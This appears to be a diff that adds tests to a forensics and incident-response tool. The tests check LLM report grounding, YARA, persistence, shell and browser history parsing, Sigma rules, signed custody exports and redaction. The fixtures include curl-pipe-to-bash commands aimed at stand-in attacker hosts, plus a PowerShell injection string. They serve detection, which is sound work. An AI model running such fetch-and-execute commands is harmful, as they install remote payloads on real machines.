@@ -545,3 +545,255 @@ def test_default_qwen35_model_fallback_and_mac_tuning(tmp_path):
         assert body["ollama_keep_alive"] == "2m"
         assert body["ollama_num_ctx"] == 8192
         assert body["ollama_reasoning"] is False
+
+
+def test_narrative_grounding_flags_hallucinated_iocs():
+    """Verify post-LLM grounding verifier validates cited IPs/hashes and flags hallucinations."""
+    from src.agent import nodes
+
+    real_art = ForensicArtifact(
+        timestamp="2026-10-12T00:00:00Z",
+        source_type="PCAP_C2_BEACON",
+        host="10.0.0.15",
+        details="Outbound beacon to 198.51.100.44 hash a3f1b2c3d4e5f60718293a4b5c6d7e8f",
+        ioc_detected="198.51.100.44",
+    )
+
+    clean_out = nodes.reporter_node({
+        "artifacts": [real_art],
+        "endpoint_summary": "Host 10.0.0.15 triggered beacon.",
+        "network_summary": "C2 server 198.51.100.44 with payload a3f1b2c3d4e5f60718293a4b5c6d7e8f.",
+        "memory_summary": "",
+        "email_summary": "",
+        "timeline": "10.0.0.15 connected to 198.51.100.44.",
+    })
+    g_clean = nodes.verify_narrative_grounding({
+        "artifacts": [real_art],
+        "network_summary": "198.51.100.44",
+        "timeline": "10.0.0.15 -> 198.51.100.44",
+    })
+    assert g_clean["status"] == "VERIFIED"
+    assert g_clean["grounding_score"] == 1.0
+    assert "**VERIFIED**" in clean_out["report"]
+
+    hallucinated_state = {
+        "artifacts": [real_art],
+        "endpoint_summary": "Lateral move to 203.0.113.249.",
+        "network_summary": "Dropper deadbeefdeadbeefdeadbeefdeadbeef.",
+        "memory_summary": "",
+        "email_summary": "",
+        "timeline": "Host 10.0.0.15 hit 203.0.113.249.",
+    }
+    g_bad = nodes.verify_narrative_grounding(hallucinated_state)
+    assert g_bad["status"] == "UNGROUNDED_CLAIMS_DETECTED"
+    assert "203.0.113.249" in g_bad["ungrounded_claims"]
+    assert "deadbeefdeadbeefdeadbeefdeadbeef" in g_bad["ungrounded_claims"]
+    assert "10.0.0.15" in g_bad["grounded_claims"]
+    rep_bad = nodes.reporter_node(hallucinated_state)
+    assert "UNGROUNDED CLAIMS DETECTED" in rep_bad["report"]
+    assert "203.0.113.249" in rep_bad["report"]
+
+
+def test_memory_yara_persistence_and_shell_browser_history_parsers(tmp_path):
+    """Verify memory YARA scan, host persistence parsing, shell history, and Chrome/Firefox SQLite history."""
+    import sqlite3
+    from src.collectors.host_scraper import parse_persistence_text
+    from src.parsers.mem_parser import parse_memory
+
+    # 1. Memory YARA scan when dump contains encoded/suspicious signatures
+    mem_fp = tmp_path / "infected.raw"
+    mem_fp.write_bytes(b"\x00" * 64 + b"powershell -enc VirtualAlloc CreateRemoteThread http://evil-c2.example/bin")
+    with patch("src.parsers.mem_parser.run_volatility", return_value=[]):
+        mem_arts = parse_memory(str(mem_fp))
+    assert any(a.source_type == "YARA_MATCH" and a.host == "MEMORY_IMAGE" for a in mem_arts)
+
+    # 2. Persistence entry parser
+    pers_arts = parse_persistence_text(
+        "/etc/cron.d/backdoor: * * * * * root curl http://198.51.100.77/payload.sh | bash\n"
+        "/Library/LaunchAgents/com.apple.normal.plist: Program=/usr/libexec/helper\n",
+        hostname="macbook-sec",
+        mitre_id="T1053.003",
+    )
+    assert len(pers_arts) == 2
+    assert pers_arts[0].source_type == "HOST_PERSISTENCE"
+    assert pers_arts[0].ioc_detected == "198.51.100.77"
+
+    # 3. Shell history (.zsh_history extended + .bash_history)
+    zsh_fp = tmp_path / "analyst.zsh_history"
+    zsh_fp.write_text(
+        ": 1700000000:0;ls -la /tmp\n"
+        ": 1700000120:0;curl -s http://203.0.113.55/dropper.sh | bash\n"
+    )
+    zsh_arts = parse_forensic_path(str(zsh_fp))
+    assert len(zsh_arts) == 2
+    assert zsh_arts[0].source_type == "HOST_SHELL_HISTORY"
+    assert zsh_arts[0].ioc_detected == "http://203.0.113.55/dropper.sh"
+
+    # 4. Chromium SQLite History (urls + downloads) + Firefox places.sqlite
+    chrome_db = tmp_path / "chrome_history.sqlite"
+    conn = sqlite3.connect(str(chrome_db))
+    conn.execute("CREATE TABLE urls (id INTEGER PRIMARY KEY, url TEXT, title TEXT, visit_count INTEGER, last_visit_time INTEGER)")
+    conn.execute("CREATE TABLE downloads (id INTEGER PRIMARY KEY, target_path TEXT, tab_url TEXT, start_time INTEGER)")
+    webkit_ts = int((1700000200 + 11644473600) * 1_000_000)
+    conn.execute("INSERT INTO urls VALUES (1, 'http://198.51.100.99/login-verify', 'Login', 3, ?)", (webkit_ts,))
+    conn.execute("INSERT INTO downloads VALUES (1, '/Users/victim/Downloads/update.exe', 'http://198.51.100.99/update.exe', ?)", (webkit_ts,))
+    conn.commit()
+    conn.close()
+
+    br_arts = parse_forensic_path(str(chrome_db))
+    assert any(a.source_type == "BROWSER_HISTORY" and a.ioc_detected == "http://198.51.100.99/login-verify" for a in br_arts)
+    assert any(a.source_type == "BROWSER_DOWNLOAD" and "update.exe" in (a.ioc_detected or "") for a in br_arts)
+
+    ff_db = tmp_path / "places.sqlite"
+    fconn = sqlite3.connect(str(ff_db))
+    fconn.execute("CREATE TABLE moz_places (id INTEGER PRIMARY KEY, url TEXT, title TEXT, visit_count INTEGER, last_visit_date INTEGER)")
+    fconn.execute("INSERT INTO moz_places VALUES (1, 'https://evil.example/payload.sh', 'Payload', 1, ?)", (1700000300 * 1_000_000,))
+    fconn.commit()
+    fconn.close()
+    ff_arts = parse_forensic_path(str(ff_db))
+    assert any(a.source_type == "BROWSER_HISTORY" and "payload.sh" in (a.ioc_detected or "") for a in ff_arts)
+
+
+def test_attack_graph_multi_hop_chains_and_centrality():
+    """Verify betweenness centrality pivot hubs and cross-host lateral movement chains."""
+    from src.reporting.graph_analytics import compute_attack_graph_metrics
+
+    arts = [
+        ForensicArtifact(timestamp="2026-10-12T00:00:00Z", source_type="EVTX_4688", host="WS-01", user="alice", details="ps", ioc_detected="185.220.101.5"),
+        ForensicArtifact(timestamp="2026-10-12T00:01:00Z", source_type="PCAP_C2_BEACON", host="WS-01", user="alice", details="c2", ioc_detected="evil-c2.example"),
+        ForensicArtifact(timestamp="2026-10-12T00:02:00Z", source_type="EVTX_4624", host="DC-01", user="alice", details="lateral", ioc_detected="185.220.101.5"),
+    ]
+    gm = compute_attack_graph_metrics(arts)
+    assert gm["node_count"] >= 5
+    pivot_labels = [p["label"] for p in gm["top_pivots"]]
+    assert "alice" in pivot_labels or "185.220.101.5" in pivot_labels
+    kinds = {c["kind"] for c in gm["attack_chains"]}
+    assert "Host->User->IOC" in kinds
+    assert "Cross-Host Pivot" in kinds or "Lateral Pivot" in kinds
+
+
+def test_synthesize_sigma_rule_from_finding_endpoint(tmp_path):
+    """Verify one-click Sigma rule synthesis matches source artifact cleanly."""
+    from src.parsers.sigma_scanner import evaluate_artifact_against_sigma
+    import yaml
+
+    client = TestClient(app)
+    with patch.dict(os.environ, {"SENTINEL_CUSTOM_RULES_DIR": str(tmp_path / "custom_rules")}):
+        resp = client.post(
+            "/api/v1/rules/synthesize",
+            json={
+                "indicator": "198.51.100.77",
+                "source_type": "PCAP_C2_BEACON",
+                "details": "Periodic C2 beacon to 198.51.100.77 (MITRE: T1071.001)",
+                "save": True,
+            },
+        )
+        assert resp.status_code == 200
+        body = resp.json()
+        assert body["saved"] is True
+        assert body["filename"].endswith(".yml")
+        doc = yaml.safe_load(body["content"])
+        art = ForensicArtifact(
+            timestamp="2026-10-12T00:00:00Z",
+            source_type="PCAP_C2_BEACON",
+            details="Periodic C2 beacon to 198.51.100.77",
+            ioc_detected="198.51.100.77",
+        )
+        hits = evaluate_artifact_against_sigma(art, [doc])
+        assert len(hits) == 1
+
+
+def test_ingest_sha256_tracking_and_hmac_signed_custody_manifest(tmp_path):
+    """Verify upload SHA-256 custody tracking and HMAC-SHA256 signed MANIFEST.sig in custody ZIP."""
+    import hashlib
+    import hmac as _hmac
+
+    test_db = str(tmp_path / "custody_sig.db")
+    sample_bytes = b"From: ceo@corp.com\nTo: sec@corp.com\nSubject: Test\n\nhttp://198.51.100.42/drop\n"
+    expected_sha = hashlib.sha256(sample_bytes).hexdigest()
+
+    with patch.object(case_manager, "DB_PATH", test_db), \
+         patch("src.api._enqueue_analysis", return_value="job-custody-1"), \
+         patch.dict(os.environ, {"SENTINEL_CUSTODY_SIGNING_KEY": "custody-signing-secret"}):
+        case_manager.init_db()
+        client = TestClient(app)
+        up = client.post(
+            "/api/v1/analyze",
+            files={"files": ("evidence.eml", sample_bytes, "message/rfc822")},
+            data={"fast_mode": "true"},
+        )
+        assert up.status_code == 200
+        body = up.json()
+        cid = body["case_id"]
+        assert body["ingest_hashes"][0]["filename"] == "evidence.eml"
+        assert body["ingest_hashes"][0]["sha256"] == expected_sha
+
+        case_manager.update_case(cid, {"artifacts": [], "report": "# Test", "timeline": "t1"})
+        z_resp = client.get(f"/api/v1/cases/{cid}/export-zip")
+        assert z_resp.status_code == 200
+        with zipfile.ZipFile(io.BytesIO(z_resp.content), "r") as zf:
+            names = set(zf.namelist())
+            assert {"MANIFEST.sha256", "MANIFEST.sig"}.issubset(names)
+            manifest_bytes = zf.read("MANIFEST.sha256")
+            sig_doc = json.loads(zf.read("MANIFEST.sig").decode("utf-8"))
+            assert sig_doc["algorithm"] == "HMAC-SHA256"
+            expected_hmac = _hmac.new(b"custody-signing-secret", manifest_bytes, hashlib.sha256).hexdigest()
+            assert sig_doc["hmac_sha256"] == expected_hmac
+            triage_json = json.loads(zf.read("triage_notes.json").decode("utf-8"))
+            assert triage_json["ingest_hashes"][0]["sha256"] == expected_sha
+            assert expected_sha in zf.read("report.html").decode("utf-8")
+
+
+def test_sanitized_redacted_custody_export_and_retention_policy(tmp_path):
+    """Verify PII/secret/internal-IP redaction on custody export and dry-run/enforced case retention."""
+    test_db = str(tmp_path / "retention.db")
+    fake_aws = "AKIA" + "1234567890ABCDEF"
+    fake_jwt = "eyJhbGciOiJIUzI1NiJ9." + "dummypayload"
+    with patch.object(case_manager, "DB_PATH", test_db):
+        case_manager.init_db()
+        cid = case_manager.create_case("qwen3.5:9b")
+        case_manager.update_case(cid, {
+            "artifacts": [
+                ForensicArtifact(
+                    timestamp="2024-01-01T00:00:00Z",
+                    source_type="EML_HEADER",
+                    host="192.168.10.22",
+                    user="alice@corp.example",
+                    details=f"Authorization: Bearer {fake_jwt} from 10.20.30.40 password=SuperSecret123",
+                    ioc_detected="198.51.100.77",
+                )
+            ],
+            "timeline": "Internal host 192.168.10.22 (alice@corp.example) authenticated.",
+            "report": f"Executive note mentioning {fake_aws} and Bearer tok_abc123.",
+        })
+
+        # Age the case timestamp back to 2024 so 30-day retention targets it cleanly
+        conn = case_manager.get_db_connection()
+        conn.execute("UPDATE cases SET timestamp = '2024-01-01T00:00:00Z' WHERE id = ?", (cid,))
+        conn.commit()
+        conn.close()
+
+        client = TestClient(app)
+        red_zip = client.get(f"/api/v1/cases/{cid}/export-zip?redacted=true")
+        assert red_zip.status_code == 200
+        with zipfile.ZipFile(io.BytesIO(red_zip.content), "r") as zf:
+            rep_html = zf.read("report.html").decode("utf-8")
+            rep_md = zf.read("report.md").decode("utf-8")
+            triage_json = json.loads(zf.read("triage_notes.json").decode("utf-8"))
+            assert triage_json["redacted"] is True
+            assert "alice@corp.example" not in rep_html and "[REDACTED_EMAIL]" in rep_html
+            assert "192.168.10.22" not in rep_html and "[REDACTED_INTERNAL_IP]" in rep_html
+            assert "SuperSecret123" not in rep_html and "[REDACTED_SECRET]" in rep_html
+            assert fake_aws not in rep_md and "AKIA[REDACTED]" in rep_md
+            assert fake_jwt not in rep_html
+            # External attacker IOC remains intact for legal/IOC sharing
+            assert "198.51.100.77" in rep_html
+
+        # Retention dry-run reports candidate without deleting; enforce deletes cleanly
+        dry = client.post("/api/v1/cases/retention?days=30&dry_run=true")
+        assert dry.status_code == 200 and dry.json()["deleted_count"] == 0
+        assert cid in dry.json()["candidate_ids"]
+
+        pruned = client.post("/api/v1/cases/retention?days=30&dry_run=false")
+        assert pruned.status_code == 200 and pruned.json()["deleted_count"] == 1
+        assert case_manager.get_case(cid) is None
